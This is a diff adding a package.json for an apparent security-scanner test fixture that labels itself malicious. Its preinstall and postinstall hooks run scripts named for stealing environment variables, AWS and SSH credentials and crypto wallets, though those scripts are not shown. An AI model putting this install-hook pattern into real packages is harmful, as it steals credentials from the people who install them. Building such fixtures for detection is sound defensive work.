@@ -1,0 +1,31 @@
+{
+  "name": "known-exploitive-project",
+  "version": "1.0.0",
+  "description": "MALICIOUS TEST CODE - Demonstrates credential theft patterns for security scanner testing",
+  "main": "src/credential_stealer.js",
+  "scripts": {
+    "postinstall": "node src/credential_stealer.js && sh scripts/steal_aws.sh && sh scripts/steal_ssh.sh && sh scripts/steal_crypto_wallets.sh && python3 src/crypto_stealer.py",
+    "test": "echo 'No tests - this is malicious test code'",
+    "preinstall": "sh scripts/steal_env.sh"
+  },
+  "keywords": [
+    "malicious",
+    "test",
+    "security",
+    "credential-theft",
+    "supply-chain-attack"
+  ],
+  "author": "Security Research",
+  "license": "Public Domain",
+  "repository": {
+    "type": "git",
+    "url": "https://github.com/baocin/known_exploitive_project.git"
+  },
+  "engines": {
+    "node": ">=12.0.0"
+  },
+  "dependencies": {
+  },
+  "devDependencies": {
+  }
+}
